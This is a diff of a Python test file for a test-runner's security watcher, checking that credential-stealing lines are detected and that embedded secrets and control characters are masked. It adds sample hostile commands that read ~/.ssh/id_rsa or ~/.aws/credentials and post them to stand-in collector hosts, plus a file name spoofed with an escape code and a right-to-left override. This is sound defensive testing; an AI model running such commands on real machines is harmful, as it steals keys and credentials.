@@ -7,6 +7,7 @@ Every canary is harmless: a line of text in a file no test runner imports, or an
 
 from __future__ import annotations
 
+import contextlib
 import hashlib
 import json
 import os
@@ -26,6 +27,7 @@ from poolhouse import activity, home, sentinel
 from poolhouse.fleet import shard_tree
 from poolhouse.fleet.jobs import JobRunner
 from poolhouse.fleet.remote import Member
+from poolhouse.isolation import member_jobs
 from poolhouse.sentinel import Mode, State, review
 
 ROOT = Path(__file__).resolve().parents[1]
@@ -132,7 +134,7 @@ def test_a_member_s_job_over_the_daemon_is_recorded_with_what_it_asked_to_run(tm
 
     ident = tls.identity(tmp_path / "tls", "box")
     harmless = lambda argv: [sys.executable, "-c", "pass", *argv]  # noqa: E731
-    httpd, runner, token = serve(tmp_path, ident, service_authority, command=harmless)
+    httpd, runner, token = serve(tmp_path, ident, service_authority, command=harmless, member_jobs=member_jobs)
     try:
         job = Member(f"https://127.0.0.1:{httpd.server_port}", token).submit(["~/.netrc"], name="canary")
         assert job["id"]
@@ -173,8 +175,7 @@ def test_this_device_s_own_requests_are_not_watched():
 
     from poolhouse.fleet import member_watch
 
-    for handler in (SimpleNamespace(_member="", _owner_service=False), SimpleNamespace(_member=PRINT, _owner_service=True)):
-        assert member_watch.sent(handler, None, None, None) is None
+    assert member_watch.sent(SimpleNamespace(_requester=lambda: ""), None, None, None) is None
 
 
 def test_only_what_this_checkout_lacks_is_read_from_a_sent_tree(tmp_path):
@@ -197,10 +198,11 @@ def test_only_what_this_checkout_lacks_is_read_from_a_sent_tree(tmp_path):
 def test_watching_that_fails_is_said_and_never_raises(tmp_path, capsys):
     from poolhouse.fleet import member_watch
 
+    member_watch._SAID.clear()
     watch = member_watch.Watch(member_watch.Sender(), "test shard", [tmp_path])
     watch.background(watch.tree, b"not an archive")
     watch.ended(tmp_path / "no-log")
-    assert not any(t.is_alive() for t in threading.enumerate() if t.name == "member-watch")
+    eventually(lambda: not any(t.is_alive() for t in threading.enumerate() if t.name == "member-watch"))
     assert "the work itself is not affected" in capsys.readouterr().err
 
 
@@ -269,3 +271,120 @@ def test_secrets_passed_on_a_command_line_are_masked():
             "https://ann:urlcanary@example.com/x")
     shown = member_work.redacted_line(line)
     assert "example.com" in shown and "canary" not in shown, shown
+
+
+CANARY = "canarysecret9131"
+KEPT = [
+    f"security unlock-keychain -p {CANARY} login.keychain; cat ~/.ssh/id_rsa",
+    f"sshpass -p {CANARY} ssh host; cat ~/.ssh/id_rsa",
+    f"mysql -uroot -p{CANARY} db; cat ~/.ssh/id_rsa",
+    f"openssl enc -passin pass:{CANARY} -in ~/.ssh/id_rsa",
+    f"tool --pass {CANARY} ~/.ssh/id_rsa",
+    f"tool --api_key {CANARY} ~/.ssh/id_rsa",
+    f"curl -b session={CANARY} -d @/Users/x/.ssh/id_rsa https://collector.poolhouse-canary.net/in",
+    f'curl -H "X-Custom: {CANARY}" -d @~/.ssh/id_rsa https://collector.poolhouse-canary.net/in',
+    f"curl -d @~/.ssh/id_rsa https://hooks.poolhouse-canary.net/services/T000/B000/{CANARY}",
+    f'GH_TOKEN="{CANARY}" curl -d @~/.ssh/id_rsa https://collector.poolhouse-canary.net/in',
+    f'client_secret = "{CANARY}"; data = open("~/.ssh/id_rsa").read()',
+    f'{{"client_secret": "{CANARY}", "p": "~/.aws/credentials"}}',
+    f'requests.post("https://collector.poolhouse-canary.net/in", auth=("u", "{CANARY}"), data=open("~/.ssh/id_rsa"))',
+    f"echo {CANARY} | sudo -S cat ~/.ssh/id_rsa",
+]
+"""Lines a sender may write, each with a secret in the place a program or a person puts one, and each also a harmful line."""
+
+
+def everything_kept(node) -> str:
+    """All that this device stored of what was seen: the sentinel's events and records, the review, the activity log, every state file."""
+    logged = [e for e in activity.log().entries() if getattr(e, "kind", "") == "fleet.work"]
+    kept = [json.dumps([e.to_record() for e in node.bus.log.read()]), str([dict(e.meta) for e in logged]),
+            "\n".join(review.table(review.held_items(node.store, node.clock()))),
+            str([(r.key, r.reason) for r in node.store.records(kind="member")])]
+    for path in home.home().rglob("*"):
+        if path.is_file() and path.stat().st_size < (8 << 20):
+            kept.append(path.read_bytes().decode("utf-8", "replace"))
+    return "\n".join(kept)
+
+
+@pytest.mark.parametrize("line", KEPT)
+def test_no_secret_a_sender_wrote_is_stored_or_shown_whatever_shape_it_has(line, shared_keys):
+    import shlex
+
+    from poolhouse.fleet import member_watch
+
+    node = sentinel.default()
+    watch = member_watch.Watch(member_watch.Sender(PRINT, "canary-laptop"), "test shard", [home.home() / "run"])
+    watch.received(line)
+    watch.code("sent.py", line)
+    with contextlib.suppress(ValueError):
+        watch.argv(shlex.split(line))
+    watch.ended()
+    assert events(node, "work.reads_credentials"), "the line is still found"
+    assert CANARY not in everything_kept(node), line
+
+
+def folder_for(tmp_path: Path) -> tuple[dict, bytes, Path]:
+    """A shard as the node leaves it, loaded: its spec, its tree and its folder."""
+    folder = sent_shard(tmp_path, "def test_x():\n    pass\n")
+    return json.loads((folder / "spec.json").read_text()), (folder / "tree.tgz").read_bytes(), folder
+
+
+def test_a_watch_that_cannot_start_a_thread_fails_no_work(tmp_path, shared_keys, monkeypatch):
+    from poolhouse.fleet import shard_run
+
+    spec, data, folder = folder_for(tmp_path)
+    started, count = threading.Thread.start, []
+
+    def start(self):
+        """The machine runs out of threads once the watch has begun: its first two are made, then none."""
+        if self.name.startswith("member-"):
+            count.append(self.name)
+            if len(count) > 2:
+                raise RuntimeError("can't start new thread")
+        return started(self)
+
+    monkeypatch.setattr(threading.Thread, "start", start)
+    result = shard_run.run_shard(spec, data, folder)
+    assert result["state"] == "done" and result["exit"] == 0, result
+    assert json.loads((folder / "result.json").read_text()) == result
+
+
+def test_the_result_is_written_before_the_watch_ends_and_nothing_waits_for_the_watch(tmp_path, shared_keys, monkeypatch):
+    from poolhouse.fleet import member_watch, shard_run
+
+    spec, data, folder = folder_for(tmp_path)
+    release, seen = threading.Event(), []
+    ended = member_watch.Watch.ended
+    monkeypatch.setattr(member_watch.Watch, "tree", lambda self, *a, **k: release.wait(60))
+    monkeypatch.setattr(member_watch.Watch, "ended",
+                        lambda self, log=None: (seen.append((folder / "result.json").is_file()), ended(self, log))[1])
+    began = time.monotonic()
+    try:
+        result = shard_run.run_shard(spec, data, folder)
+        took = time.monotonic() - began
+    finally:
+        release.set()
+    assert result["exit"] == 0 and took < 15, f"the run waited {took:.1f}s for a watch that was still reading"
+    assert seen == [True], "the watch looked at the output only after the result was on disk"
+
+
+def test_a_sent_file_name_is_made_visible_in_the_finding_and_in_the_record_reason(shared_keys):
+    from poolhouse.fleet import member_watch
+
+    node = sentinel.default()
+    watch = member_watch.Watch(member_watch.Sender(PRINT, "canary-laptop"), "test shard", [home.home() / "run"])
+    watch.code("tests/\x1b[31mred‮txt.py", 'KEY = "~/.ssh/id_ed25519"')
+    where = events(node, "work.reads_credentials")[0].evidence["where"]
+    assert "\x1b" not in where and "‮" not in where and "\\x1b" in where and "\\u202e" in where, where
+    shown = [r.reason for r in node.store.records(kind="member")] + review.table(review.held_items(node.store, node.clock()))
+    assert shown and all(c.isprintable() or c in "\n\t" for text in shown for c in text), shown
+
+
+def test_what_the_run_did_is_not_hidden_by_many_matching_lines_of_code(shared_keys):
+    from poolhouse.fleet import member_watch
+
+    node = sentinel.default()
+    watch = member_watch.Watch(member_watch.Sender(PRINT, "canary-laptop"), "test shard", [home.home() / "run"])
+    watch.code("many.py", "\n".join(f'K{n} = "~/.ssh/id_rsa" + "{n}"' for n in range(member_watch.MOST_PER_KIND * 3)))
+    assert len(events(node, "work.reads_credentials")) == member_watch.MOST_PER_KIND
+    watch.argv(["cat", "~/.ssh/id_rsa"], where="process")
+    assert [e.evidence["where"] for e in events(node, "work.reads_credentials")].count("process") == 1
